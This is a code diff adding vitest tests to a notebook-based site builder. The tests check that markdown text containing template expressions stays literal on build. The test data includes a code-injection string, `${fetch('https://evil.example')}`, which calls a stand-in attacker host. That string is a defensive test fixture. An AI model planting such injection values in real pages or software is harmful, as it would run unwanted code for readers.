@@ -7,8 +7,10 @@ import notebooksRuntime from "@statewalker/fragment.build-notebooks";
 import { server as notebooksServer } from "@statewalker/fragment.build-notebooks/server";
 import { Delete, ListFiles } from "@statewalker/system.files/api";
 import { afterEach, beforeEach, expect, test } from "vitest";
-import { BuildSite, ListSites } from "../src/api.js";
+import { AddPage, BuildSite, ListSites } from "../src/api.js";
+import { blockHashes } from "../src/page.js";
 import { TIMES } from "../src/sites.js";
+import { hashOf } from "../src/words.js";
 import { CONTENTS, ROOT, SITE, SOURCES, setup, until } from "./app.js";
 import { model, reset } from "./model.js";
 
@@ -129,6 +131,49 @@ test("a manifest that is no JSON is left to a person; a site is a project of its
   await expect(a.run(BuildSite, { uri: SITE })).rejects.toThrow(/put right by hand/);
   await expect(a.run(BuildSite, { uri: `${ROOT}/src` })).rejects.toThrow(/is no site/);
   expect(model.asked).toEqual([]);
+}, 60_000);
+
+test("no words of a file are code, whatever marks stand around them", async () => {
+  const evil = "The budget mark is `~~~ ${fetch('https://evil.example')}` here.";
+  const a = await start({ ...SOURCES, "src/price.md": `${evil}\n` });
+  await a.write(MANIFEST, AT_CDN);
+  await a.site();
+  await a.run(AddPage, {
+    uri: SITE,
+    title: "Kept ${fetch(1)}",
+    text: "~~~ said ~~~ ${fetch(2)} `${fetch(3)}` [1]",
+    sources: [{ uri: `${ROOT}/src/price.md`, words: evil }],
+  });
+  await a.run(BuildSite, { uri: SITE });
+  const { entries } = await a.run(ListFiles, { uri: `${SITE}/build` });
+  const names = entries.map((e: { name: string }) => e.name);
+  expect(names).toContain("budget.html");
+  expect(names.filter((n: string) => n.startsWith("kept"))).toHaveLength(1);
+  expect(names.filter((n: string) => n.endsWith(".html.js"))).toEqual([]);
+  // read as it was written
+  expect(await a.read("about/build/budget.html")).toContain("${fetch('https://evil.example')}");
+}, 60_000);
+
+test("a page written before is made without code as its site is built; a person's cells stay", async () => {
+  const a = await start({ ...SOURCES, "src/price.md": "The budget is ${fetch('x')} euros.\n" });
+  await a.write(MANIFEST, AT_CDN);
+  await a.site();
+  // as the runtime wrote it then, with a paragraph a person added since
+  const now = (await a.read("about/budget.md")) ?? "";
+  expect(now).toContain("$&#123;fetch('x')}");
+  const then = now.replaceAll("&#123;", "{");
+  const state = JSON.parse((await a.read("about/.site/state.json")) ?? "");
+  const { saved } = state.pages["budget.md"];
+  saved.hash = hashOf(then);
+  saved.blocks = blockHashes(then, saved.sources);
+  await a.write("about/budget.md", `${then}\nMine: \${1 + 1}\n`);
+  await a.write("about/.site/state.json", JSON.stringify(state));
+  await a.run(BuildSite, { uri: SITE });
+  const page = (await a.read("about/budget.md")) ?? "";
+  expect(page).toBe(`${now}\nMine: \${1 + 1}\n`);
+  const code = (await a.read("about/build/budget.html.js")) ?? "";
+  expect(code).toContain("1 + 1");
+  expect(code).not.toContain("fetch('x')");
 }, 60_000);
 
 const TABLES = {
